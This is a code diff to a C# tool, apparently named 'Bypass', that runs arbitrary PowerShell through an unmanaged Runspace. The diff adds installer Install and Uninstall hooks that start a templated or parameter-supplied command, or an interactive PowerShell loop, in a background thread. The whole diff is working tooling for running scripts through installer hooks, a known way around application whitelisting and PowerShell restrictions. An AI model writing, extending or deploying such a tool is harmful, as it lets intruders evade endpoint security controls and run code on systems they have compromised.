@@ -2,26 +2,39 @@ using System;
 using System.Management.Automation;
 using System.Management.Automation.Runspaces;
 using System.Collections.ObjectModel;
-
+using System.Collections;
+using System.ComponentModel;
+using System.Threading;
+using System.IO;
 
 namespace Bypass
 {
     public class Program
     {
-        static void Main(string[] args)
+        public static void Main(string[] args)
         {
-            if (args.Length > 0 && args[0] == "interactive")
+            if (args.Length > 0 && args[0] != null)
             {
-                run_interactive();
+                if (args[0] == "interactive")
+                {
+                    run_interactive();
+                }
+                else
+                {
+                    run(args[0]);   
+                }
             }
             else
             {
-                run();
+                run(null);
             }
         }
 
         public static void run_interactive()
         {
+
+            Stream inputStream = Console.OpenStandardInput(8192);
+            Console.SetIn(new StreamReader(inputStream, Console.InputEncoding, false, 8192));
             Console.WriteLine("[*] Initializing persistent Runspace...");
             
             // 2. Establish a persistent Runspace and open it
@@ -72,13 +85,17 @@ namespace Bypass
             runspace.Close();            
 
         }
-        public static void run()
+        public static String defaultCommand = "{cmd}";
+        public static void run(string cmd)
         {
             Runspace rs = RunspaceFactory.CreateRunspace();
             rs.Open();
             PowerShell ps = PowerShell.Create();
             ps.Runspace = rs;            
-            String cmd = "{cmd}";
+            if (string.IsNullOrEmpty(cmd))
+            {
+                cmd = defaultCommand;
+            }
             ps.AddScript(cmd);
             ps.Invoke();
             foreach (var err in ps.Streams.Error)
@@ -93,12 +110,34 @@ namespace Bypass
     {
         public override void Uninstall(System.Collections.IDictionary savedState)
         {
-            if (this.Context.Parameters.ContainsKey("interactive"))
+            LaunchThread();
+        }
+
+        public override void Install(System.Collections.IDictionary savedState)
+        {
+            LaunchThread();
+        }
+
+        private void LaunchThread()
+        {
+            Thread thread = null;
+            if (Context.Parameters.ContainsKey("interactive"))
             {
-               Program.run_interactive();
+                thread = new Thread(new ThreadStart(Program.run_interactive));
             }
-            else {
-                Program.run();
+            else if (Context.Parameters.ContainsKey("cmd"))
+            {
+                string cmd = Context.Parameters["cmd"];
+                thread = new Thread(new ThreadStart(() => Program.run(cmd)));
+            }
+            else
+            {
+                thread = new Thread(new ThreadStart(() => Program.run(null)));
+            }
+            if (thread != null)
+            {
+                thread.IsBackground = false;
+                thread.Start();
             }
         }
     }
